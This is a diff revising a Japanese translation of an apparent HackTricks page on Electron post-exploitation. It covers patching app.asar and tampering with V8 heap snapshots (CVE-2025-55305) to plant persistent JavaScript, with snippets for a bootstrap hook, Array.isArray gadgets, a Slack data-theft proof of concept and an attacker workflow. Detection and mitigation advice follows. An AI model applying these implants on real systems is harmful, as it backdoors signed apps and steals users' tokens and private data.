@@ -1,29 +1,29 @@
-# Electronのローカルコードインジェクションとスナップショットの改ざん
+# <span class="translation-source-anchor" id="electron-local-code-injection-and-snapshot-tampering"></span>Electronのローカルコードインジェクションとスナップショット改ざん
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Electronのローカルコードインジェクション
+## <span class="translation-source-anchor" id="electron-local-code-injection"></span>Electronのローカルコードインジェクション
 
-ローカルにインストールされたElectronアプリケーションを変更またはインストルメントできる場合、任意のJavaScriptを実行させられる可能性があります。以下を参照してください。
+ローカルにインストールされたElectronアプリを変更または計測できる場合、任意のJavaScriptを実行させられる可能性があります。詳しくは次を参照してください：
 
 
 {{#ref}}
 ../../macos-hardening/macos-security-and-privilege-escalation/macos-proces-abuse/macos-electron-applications-injection.md
 {{#endref}}
 
-ローカルのNode inspectorまたはChromium DevToolsのデバッグサーフェスについては、[Node inspector/CEF debug abuse](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md)を参照してください。
+ローカルのNodeインスペクターまたはChromium DevToolsのデバッグ用インターフェースについては、[Nodeインスペクター／CEFデバッグの悪用](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md)を参照してください。
 
-## Post-exploitation: ASAR/メインプロセスへのインプラント
+## <span class="translation-source-anchor" id="post-exploitation-asarmain-process-implants"></span>侵害後：ASAR／メインプロセスへのインプラント
 
-Electronアプリのリソースディレクトリへの**書き込みアクセス**を得た場合、非常に実用的なPost-exploitation手法として、**`app.asar`**（またはアプリが読み込むJSエントリーポイント）にパッチを適用し、ユーザーがアプリを再起動するのを待つ方法があります。レンダラーのみで動作するXSSとは異なり、**メインプロセス**から読み込まれるコードはアプリの**Node.jsランタイム**で実行されるため、通常は**ファイルシステム**へのアクセス、コマンドの起動、Electron APIのフック、認証済みアプリケーション状態の調査が可能です。<sup>[[1]](#references)[[7]](#references)[[8]](#references)</sup>
+Electronアプリのリソースディレクトリへの**書き込みアクセス**を得た場合、侵害後に実行できる非常に実用的な手口は、`app.asar`に**パッチを適用する**（または、アプリが読み込むJSエントリーポイントにパッチを適用する）ことです。その後、ユーザーがアプリを再起動するのを待ちます。レンダラープロセスだけで起きるXSSとは異なり、**メインプロセス**から読み込まれたコードは、アプリの**Node.jsランタイム**で実行されるため、通常は**ファイルシステム**にアクセスし、コマンドを起動し、Electron APIにフックを仕掛け、認証済みのアプリケーション状態を調べることもできます。<sup>[[1]](#references)[[7]](#references)[[8]](#references)</sup>
 
-一般的なワークフロー:
+典型的な手順：
 
-1. `app.asar`を展開し、`package.json`の`main`または既存の起動ロジックから実際のブートストラップファイルを特定する。
-2. **メインプロセス**に小さなローダー（またはpreload/メインプロセスフック）を追加し、アーカイブを再パッケージする。
-3. アプリケーションが再び起動するのを待ち、ユーザーがデスクトップアプリのロックを解除するか認証した後、インプラントを使ってランタイムデータを取得する。
+1. `app.asar`を展開し、`package.json`（`main`）または既存の起動処理から、実際のブートストラップファイルを特定します。
+2. **メインプロセス**に小さなローダー（またはプリロード／メインプロセスのフック）を追加し、アーカイブを再パッケージします。
+3. アプリケーションが再び起動するのを待ち、ユーザーがデスクトップアプリのロックを解除するか認証した後、インプラントを使って実行時データを取得します。
 
-最小限のブートストラップパッチの例:
+最小限のブートストラップパッチの例：
 
 ```javascript
 // Added near the application main entrypoint
@@ -38,34 +38,33 @@ session.defaultSession.webRequest.onBeforeSendHeaders((details, callback) => {
 cp.exec("id")
 ```
 
-実用上の影響:
+実用上の影響：
 
-- **信頼されたクライアントからのデータ窃取**: デスクトップアプリがユーザーのデータを復号または読み込むと、implantは実行時にそのデータを読み取れます。そのため、**E2EE messaging clients**（Signal/Slack/Mattermost）や**vault/secret managers**は、エンドポイント層でも依然として興味深い標的です。
-- **セッション/tokenの悪用**: Electron implantsは、実行中のクライアントに公開されるアプリのcookie、bearer token、request header、workspace file、repo credentialを窃取できます（例: 認証済みのVS Code extensionsやGit integrations）。
-- **被害者コンテキストを利用したpivoting**: パッチを適用したアプリは、被害者のworkstation経由でrequestをproxyし、raw tokenを窃取するだけでなく、被害者のIP、TLS fingerprint、アプリケーションsessionを再利用できます。
+- **信頼されたクライアントからのデータ窃取**：デスクトップアプリがユーザーのデータを復号または読み込むと、インプラントは実行時にそのデータを読み取れます。このため、**E2EEメッセージングクライアント**（Signal／Slack／Mattermost）や**保管庫／シークレット管理ツール**は、エンドポイント層でも依然として興味深い標的です。
+- **セッション／トークンの悪用**：Electronインプラントは、実行中のクライアントから参照できるアプリのCookie、ベアラートークン、リクエストヘッダー、ワークスペースファイル、リポジトリの認証情報を窃取できます（たとえば、認証済みのVS Code拡張機能やGit連携機能など）。
+- **被害者のコンテキストを利用したピボット**：パッチを適用したアプリは、単に生のトークンを外部へ送信するのではなく、被害者のIPアドレス、TLSフィンガープリント、アプリケーションセッションを再利用して、被害者のワークステーション経由でリクエストを中継できます。
 
 > [!NOTE]
-> 標的で**ASAR integrity** / **OnlyLoadAppFromAsar**または強化されたElectron **fuses**が有効になっている場合、別のローカルコード読み込みprimitive（例: fuseの悪用やsnapshot tampering）が必要になることがあります。ローカルimplantの選択肢やfuseの詳細については、macOS固有のinjectionページを参照してください。
+> 標的が**ASAR整合性**／**OnlyLoadAppFromAsar**または強化されたElectronの**fuse**を有効にしている場合、別のローカルコード読み込み手段（たとえば、fuseの悪用やスナップショットの改ざん）が必要になることがあります。ローカルインプラントの他の選択肢とfuseの詳細については、macOS固有のインジェクションのページを参照してください。
 
-## V8 heap snapshot tamperingによるローカルバックドア化（Electron/Chromium）– CVE-2025-55305
+## <span class="translation-source-anchor" id="local-backdooring-via-v8-heap-snapshot-tampering-electronchromium--cve-2025-55305"></span>V8ヒープスナップショットの改ざんによるローカルバックドア化（Electron／Chromium）– CVE-2025-55305
 
-ElectronおよびChromiumベースのアプリは、起動時に事前構築されたV8 heap snapshot（v8_context_snapshot.bin、必要に応じてbrowser_v8_context_snapshot.bin）をdeserializeし、各V8 isolate（main、preload、renderer）を初期化します。従来、Electronのintegrity fusesはこれらのsnapshotを実行可能コンテンツとして扱わなかったため、fuseベースのintegrity enforcementとOSのcode-signing checksの両方を回避できました。その結果、ユーザーが書き込み可能なインストール先にあるsnapshotを置き換えることで、署名済みbinaryやASARを変更せずに、アプリ内でステルス性の高い永続的なコード実行が可能でした。<sup>[[2]](#references)</sup>
+ElectronおよびChromiumベースのアプリは、起動時にビルド済みのV8ヒープスナップショット（`v8_context_snapshot.bin`、および任意で`browser_v8_context_snapshot.bin`）をデシリアライズし、各V8アイソレート（メイン、プリロード、レンダラー）を初期化します。従来、Electronの整合性fuseはこれらのスナップショットを実行可能コンテンツとして扱わなかったため、fuseベースの整合性強制とOSのコード署名チェックの両方をすり抜けていました。その結果、ユーザーが書き込み可能なインストール先でスナップショットを置き換えると、署名済みバイナリやASARを変更することなく、アプリ内でステルス性の高い永続的なコード実行が可能でした。<sup>[[2]](#references)</sup>
 
-主なポイント
-- Integrity gap: EnableEmbeddedAsarIntegrityValidationとOnlyLoadAppFromAsarはASAR内のアプリJavaScriptを検証しますが、V8 heap snapshotは対象外でした（CVE-2025-55305）。Chromiumも同様にsnapshotのintegrityを検証しません。<sup>[[3]](#references)[[4]](#references)</sup>
-- 攻撃の前提条件: アプリのインストールディレクトリへのローカルファイル書き込み。ElectronアプリやChromium browsersがユーザー書き込み可能なパス（例: Windowsの%AppData%\Local、macOSの条件付きで/Applications）にインストールされているシステムでは、よく見られます。
-- 影響: 頻繁に使用されるbuiltin（「gadget」）をclobberすることで、任意のisolate内で攻撃者のJavaScriptを確実に実行でき、永続化とcode-signing verificationの回避が可能になります。
-- 影響を受ける範囲: Electron apps（fusesが有効な場合も含む）およびユーザー書き込み可能な場所からsnapshotを読み込むChromiumベースのbrowsers。
+### <span class="translation-source-anchor" id="key-points"></span>要点
 
-Chromiumをビルドせずにmalicious snapshotを生成する
-- 事前構築済みのelectron/mksnapshotを使ってpayload JSをsnapshotにコンパイルし、アプリのv8_context_snapshot.binを上書きします。<sup>[[5]](#references)[[6]](#references)</sup>
+- 整合性の抜け穴：`EnableEmbeddedAsarIntegrityValidation`と`OnlyLoadAppFromAsar`はASAR内のアプリJavaScriptを検証しますが、V8ヒープスナップショットは対象外でした（CVE-2025-55305）。Chromiumも同様に、スナップショットの整合性を検証しません。<sup>[[3]](#references)[[4]](#references)</sup>
+- 攻撃の前提条件：アプリのインストールディレクトリへのローカルファイル書き込み。ElectronアプリやChromiumブラウザーがユーザーの書き込み可能なパス（例：Windowsでは%AppData%\Local、macOSでは注意点はあるものの /Applications）にインストールされているシステムでは、これは一般的です。
+- 影響：頻繁に使用される組み込み機能（「ガジェット」）を改ざんすることで、あらゆる分離環境で攻撃者のJavaScriptを確実に実行でき、永続化とコード署名検証の回避が可能になります。
+- 影響を受ける範囲：Electronアプリ（fuseが有効な場合も含む）およびユーザーが書き込み可能な場所からスナップショットを読み込むChromiumベースのブラウザー。
 
-最小限のpayload例（クラッシュを強制して実行を確認する）
+### <span class="translation-source-anchor" id="generating-a-malicious-snapshot-without-building-chromium"></span>Chromiumをビルドせずに悪意あるスナップショットを生成する
+
+- ビルド済みの`electron-mksnapshot`パッケージを使用してペイロードJSをスナップショットにコンパイルし、アプリケーションの`v8_context_snapshot.bin`を上書きします。<sup>[[5]](#references)[[6]](#references)</sup>
+
+`Array.isArray`が呼び出されたときに例外をスローする最小限のペイロード：
+
 ```js
-// Build snapshot from this payload
-// npx -y electron-mksnapshot@37.2.6 "/abs/path/to/payload.js"
-// Replace the application’s v8_context_snapshot.bin with the generated file
-
 const orig = Array.isArray;
 
 // Use Array.isArray as a ubiquitous gadget
@@ -75,11 +74,13 @@ Array.isArray = function () {
 };
 ```
 
-Isolateを考慮したpayloadのルーティング（mainとrendererで異なるコードを実行）
-- main processの検出: process.pid、process.binding()、process.dlopenなどのNode専用グローバルは、main processのisolateで利用できます。
-- browser/rendererの検出: alertなどのbrowser専用グローバルは、documentコンテキストで実行すると利用できます。
+### <span class="translation-source-anchor" id="isolate-aware-payload-routing-run-different-code-in-main-vs-renderer"></span>分離環境を考慮したペイロードの振り分け（メインとレンダラーで異なるコードを実行）
 
-main processのNode機能を一度だけ調べるgadgetの例
+- メインプロセスの検出：`process.pid`、`process.binding()`、`process.dlopen`などのNode専用グローバルは、メインプロセスの分離環境で利用できます。
+- ブラウザー／レンダラーの検出：`alert`などのブラウザー専用グローバルは、ドキュメントのコンテキストで実行すると利用できます。
+
+#### <span class="translation-source-anchor" id="example-gadget-that-probes-main-process-node-capabilities-once"></span>メインプロセスのNode機能を一度だけ調べるガジェットの例
+
 ```js
 const orig = Array.isArray;
 
@@ -109,7 +110,8 @@ Array.isArray = function() {
 };
 ```
 
-Renderer/browser-context のデータ窃取 PoC（例: Slack）
+#### <span class="translation-source-anchor" id="rendererbrowser-context-data-theft-poc-eg-slack"></span>レンダラー／ブラウザーコンテキストでのデータ窃取PoC（例：Slack）
+
 ```js
 const orig = Array.isArray;
 Array.isArray = function() {
@@ -134,36 +136,39 @@ Array.isArray = function() {
 };
 ```
 
-Operator workflow
-1) Array.isArray などの一般的な組み込み機能を上書きする payload.js を作成し、必要に応じて isolate ごとに分岐させる。
-2) Chromium のソースなしで snapshot をビルドする:
-   - npx -y electron-mksnapshot@37.2.6 "/abs/path/to/payload.js"
-3) 対象アプリケーションの snapshot ファイルを上書きする:
-   - v8_context_snapshot.bin (常に使用される)
-   - browser_v8_context_snapshot.bin (LoadBrowserProcessSpecificV8Snapshot fuse が使われている場合)
-4) アプリケーションを起動する。選択した組み込み機能が使われるたびに gadget が実行される。
+### <span class="translation-source-anchor" id="operator-workflow"></span>攻撃者の作業手順
 
-Notes and considerations
-- 完全性チェック／署名の回避: snapshot ファイルはコード署名チェックでネイティブ実行ファイルとして扱われず、歴史的に Electron の fuses や Chromium の完全性制御の対象にもなっていませんでした。
-- 永続化: ユーザーが書き込み可能なインストール先で snapshot を置き換えると、通常はアプリの再起動後も変更が残り、署名済みの正規アプリに見えます。
-- Chromium ブラウザー: 同じ改ざん手法は、ユーザーが書き込み可能な場所にインストールされた Chrome／派生ブラウザーにも適用できます。Chrome には別の完全性緩和策がありますが、物理的にローカルで行われる攻撃は脅威モデルの対象外であると明記されています。<sup>[[9]](#references)[[10]](#references)</sup>
+1) 一般的な組み込み機能（例：`Array.isArray`）を改ざんし、必要に応じて分離環境ごとに処理を分岐する`payload.js`を作成します。
+2) Chromiumのソースを使わずに、対象のElectronのメジャーバージョンに合ったメジャーバージョンの`electron-mksnapshot`を使ってスナップショットをビルドします。<sup>[[6]](#references)</sup>
+   - `npx -y electron-mksnapshot@37.2.6 "/abs/path/to/payload.js"`
+3) fuseの設定に応じて、対象アプリケーションのスナップショットファイルを上書きします。<sup>[[3]](#references)</sup>
+   - `v8_context_snapshot.bin`（メイン以外のプロセスで使用。別個のブラウザースナップショット用fuseが有効でない場合は、メインプロセスでも使用）
+   - `browser_v8_context_snapshot.bin`（`LoadBrowserProcessSpecificV8Snapshot`が有効な場合にメインプロセスで使用）
+4) アプリケーションを起動すると、選択した組み込み機能が使われるたびにガジェットが実行されます。
 
-Detection and mitigations
-- snapshot を実行可能なコンテンツとして扱い、完全性の適用対象に含める (CVE-2025-55305 の修正)。
-- 管理者のみが書き込み可能なインストール先を優先する。v8_context_snapshot.bin と browser_v8_context_snapshot.bin のハッシュを記録し、監視する。
-- ランタイム初期の組み込み機能の上書きや予期しない snapshot の変更を検出する。デシリアライズされた snapshot が期待値と一致しない場合はアラートを出す。
+### <span class="translation-source-anchor" id="notes-and-considerations"></span>注意事項と検討事項
+
+- 整合性／署名の回避：コード署名チェックではスナップショットファイルはネイティブ実行ファイルとして扱われず、また歴史的にElectronのfuseやChromiumの整合性制御の対象外でした。
+- 永続化：ユーザーが書き込み可能なインストール先でスナップショットを置き換えると、通常はアプリの再起動後も変更が残り、署名済みの正規アプリのように見えます。
+- Chromiumブラウザー：同じ改ざん手法は、ユーザーが書き込み可能な場所にインストールされたChromeやその派生ブラウザーにも当てはまります。Chromeにはほかの整合性対策がありますが、物理的なローカル攻撃は脅威モデルの対象外であると明示しています。<sup>[[9]](#references)[[10]](#references)</sup>
+
+### <span class="translation-source-anchor" id="detection-and-mitigations"></span>検出と緩和策
+
+- スナップショットを実行可能コンテンツとして扱い、整合性の強制適用の対象に含めます（CVE-2025-55305の修正）。
+- 管理者のみが書き込み可能なインストール先を優先し、`v8_context_snapshot.bin` と `browser_v8_context_snapshot.bin` のハッシュを基準値として記録・監視します。
+- ランタイム初期段階での組み込み機能の改ざんや予期しないスナップショットの変更を検知し、デシリアライズされたスナップショットが期待値と一致しない場合に警告します。
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [JS-Tap v3: JavaScript implant によるエンドポイントの Post-Exploitation](https://trustedsec.com/blog/js-tap-v3-endpoint-post-exploitation-with-javascript-implants)
-- [2] [コード完全性チェックを回避し、Signal、1Password、Slack などにローカルでバックドアを仕込む](https://blog.trailofbits.com/2025/09/03/subverting-code-integrity-checks-to-locally-backdoor-signal-1password-slack-and-more/)
-- [3] [Electron の fuses](https://www.electronjs.org/docs/latest/tutorial/fuses)
-- [4] [Electron の ASAR 完全性](https://www.electronjs.org/docs/latest/tutorial/asar-integrity)
-- [5] [V8 カスタム起動 snapshot](https://v8.dev/blog/custom-startup-snapshots)
+- [1] [JS-Tap v3：JavaScriptインプラントによるエンドポイント侵害後の活動](https://trustedsec.com/blog/js-tap-v3-endpoint-post-exploitation-with-javascript-implants)
+- [2] [コード整合性チェックを回避してSignal、1Password、Slackなどにローカルバックドアを仕込む](https://blog.trailofbits.com/2025/09/03/subverting-code-integrity-checks-to-locally-backdoor-signal-1password-slack-and-more/)
+- [3] [Electronのフューズ](https://www.electronjs.org/docs/latest/tutorial/fuses)
+- [4] [Electron ASARの整合性](https://www.electronjs.org/docs/latest/tutorial/asar-integrity)
+- [5] [V8カスタム起動スナップショット](https://v8.dev/blog/custom-startup-snapshots)
 - [6] [electron/mksnapshot](https://github.com/electron/mksnapshot)
 - [7] [MITRE ATT&CK T1218.015](https://attack.mitre.org/techniques/T1218/015/)
 - [8] [Loki C2](https://github.com/boku7/Loki/)
-- [9] [Chromium: 署名されていないコードの読み込みを無効化 (CIG)](https://chromium.googlesource.com/chromium/src/+/refs/heads/lkgr/docs/design/sandbox.md#disable-loading-of-unsigned-code-cig)
-- [10] [Chrome セキュリティ FAQ: 物理的にローカルで行われる攻撃は対象外](https://chromium.googlesource.com/chromium/src/+/HEAD/docs/security/faq.md#why-arent-physically_local-attacks-in-chromes-threat-model)
+- [9] [Chromium：署名されていないコードの読み込みを無効化（CIG）](https://chromium.googlesource.com/chromium/src/+/refs/heads/lkgr/docs/design/sandbox.md#disable-loading-of-unsigned-code-cig)
+- [10] [ChromeセキュリティFAQ：物理的にローカルな攻撃は対象外](https://chromium.googlesource.com/chromium/src/+/HEAD/docs/security/faq.md#why-arent-physically_local-attacks-in-chromes-threat-model)
 
 {{#include ../../banners/hacktricks-training.md}}
